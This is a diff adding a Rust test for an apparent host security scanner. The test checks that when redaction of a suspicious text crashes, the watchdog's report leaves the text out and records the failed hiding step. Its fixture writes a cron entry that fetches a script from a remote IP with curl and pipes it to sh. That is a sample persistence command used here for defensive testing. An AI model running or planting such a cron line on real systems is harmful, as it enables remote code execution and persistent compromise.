@@ -384,3 +384,35 @@ fn a_socket_list_cut_short_by_the_time_makes_the_report_incomplete() {
     assert!(why.contains("net_proc"), "{why}");
     assert!(report.to_text(false).contains("Scan incomplete"), "the verdict must not say all is well");
 }
+
+#[test]
+fn the_report_of_the_watchdog_also_leaves_out_a_text_whose_hiding_crashes() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path().join("root");
+    system(&root);
+    write(&root, "/etc/cron.d/one", "* * * * * root curl -s http://198.51.100.7/ZqCRASH | sh\n");
+    let (sent, got) = mpsc::channel();
+    let opts = ScanOptions {
+        modules: vec![ModuleId::Persistence, ModuleId::Kernel],
+        time: TimeLimits {
+            test_times: times(1, 1),
+            test_stalls: vec![(ModuleId::Kernel, Stall::Never)],
+            test_redaction_crash: Some("ZqCRASH".to_string()),
+            on_hang: Some(OnHang {
+                write: Arc::new(move |report: Report| {
+                    let _ = sent.send(report);
+                }),
+                end_process: false,
+            }),
+            ..Default::default()
+        },
+        ..ScanOptions::default()
+    };
+    std::thread::spawn(move || run_scan(&SysRoot::new(&root), &Config::default(), &opts, &|_| {}));
+    let report = got.recv_timeout(Duration::from_secs(30)).expect("the watchdog wrote no report");
+    let json = serde_json::to_string(&report).expect("json");
+    assert!(!json.contains("ZqCRASH"), "the original text is nowhere in the report");
+    assert!(json.contains(scanner::redact::UNCHECKED));
+    assert!(report.failed_steps.iter().any(|s| s == scanner::scan::HIDING_FAILED), "{:?}", report.failed_steps);
+    assert!(report.kept_from_a_baseline().iter().any(|s| s.contains(scanner::scan::HIDING_FAILED)));
+}
